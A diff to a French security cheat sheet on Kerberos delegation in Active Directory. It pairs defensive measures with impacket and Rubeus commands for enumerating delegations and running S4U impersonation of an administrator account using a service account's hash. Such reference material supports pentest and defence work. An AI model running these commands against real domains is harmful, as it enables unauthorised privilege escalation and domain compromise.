@@ -43,6 +43,6 @@ sections:
       - "**Parade** : comptes gMSA, retirer les délégations inutiles, marquer les comptes sensibles `NOT_DELEGATED`."
   - titre: Outils
     points:
-      - "`impacket-findDelegation domaine.lab/utilisateur:motdepasse` — liste les délégations"
-      - "`impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur domaine/svc-web -hashes :<hash>`"
+      - "`impacket-findDelegation domaine.lab/utilisateur:motdepasse -dc-ip 10.0.0.10` — liste les délégations contraintes, RBCD et non contraintes."
+      - "`impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur -dc-ip 10.0.0.10 domaine.lab/svc-web -hashes :<hash>` (ou `-aesKey`, ou `-k -no-pass` avec le TGT du compte de service) puis `export KRB5CCNAME=administrateur.ccache`."
       - "Rubeus `s4u /user:svc-web /rc4:<hash> /impersonateuser:administrateur /msdsspn:cifs/srv01`"
